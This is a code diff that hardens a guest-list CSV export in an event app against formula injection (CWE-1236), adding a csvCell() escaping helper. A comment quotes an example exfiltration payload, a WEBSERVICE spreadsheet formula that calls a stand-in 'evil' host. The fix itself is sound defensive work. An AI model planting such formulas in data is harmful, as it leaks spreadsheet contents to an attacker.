@@ -12,6 +12,20 @@ import { fetchDefaultEvent } from '../../services/events';
 import { generateQrDataUrl, downloadQrImage, getInvitationUrl, exportQrZip } from '../../lib/qr';
 import type { GuestWithRedemptions, Event, Guest } from '../../types';
 
+/**
+ * SEC-004: Escape a value for safe CSV output. Cells that begin with
+ * `=`, `+`, `-`, `@`, TAB or CR are fed to Excel/Sheets as formulas
+ * (CSV Injection / CWE-1236). We prefix a single-quote to neutralize
+ * the formula, always wrap in double-quotes, and escape embedded quotes
+ * by doubling them per RFC 4180.
+ */
+function csvCell(raw: unknown): string {
+  const s = String(raw ?? '');
+  const needsFormulaEscape = /^[=+\-@\t\r]/.test(s);
+  const safe = needsFormulaEscape ? `'${s}` : s;
+  return `"${safe.replace(/"/g, '""')}"`;
+}
+
 type StatusFilter = 'all' | 'invited' | 'confirmed' | 'declined' | 'attended' | 'no_seat' | 'with_seat';
 type SortBy = 'name' | 'seat';
 type ViewMode = 'list' | 'groups';
@@ -189,18 +203,22 @@ export default function Guests() {
   }
 
   function exportCSV() {
-    const header = 'Nombre,Teléfono,Grupo,Acompañantes,Silla,Comida,Bebida,Pastel,Estado,RSVP\n';
+    // SEC-004: every cell passes through csvCell() so a guest name like
+    // `=WEBSERVICE("http://evil/?x=" & A1)` can't exfiltrate data when
+    // the CSV is opened in Excel or Sheets.
+    const header = ['Nombre','Teléfono','Grupo','Acompañantes','Silla','Comida','Bebida','Pastel','Estado','RSVP']
+      .map(csvCell).join(',') + '\n';
     const rows = guests.map(g => [
-      `"${g.name.replace(/"/g, '""')}"`,
-      g.phone || '',
-      g.group_name || '',
-      g.plus_ones,
-      g.seat_number || '',
-      g.food_quota,
-      g.drink_quota,
-      g.cake_quota,
-      g.status,
-      g.rsvp_confirmed ? 'Sí' : (g.rsvp_confirmed_at ? 'No' : 'Pendiente'),
+      csvCell(g.name),
+      csvCell(g.phone || ''),
+      csvCell(g.group_name || ''),
+      csvCell(g.plus_ones),
+      csvCell(g.seat_number || ''),
+      csvCell(g.food_quota),
+      csvCell(g.drink_quota),
+      csvCell(g.cake_quota),
+      csvCell(g.status),
+      csvCell(g.rsvp_confirmed ? 'Sí' : (g.rsvp_confirmed_at ? 'No' : 'Pendiente')),
     ].join(',')).join('\n');
     const blob = new Blob(['\ufeff' + header + rows], { type: 'text/csv;charset=utf-8' });
     const url = URL.createObjectURL(blob);
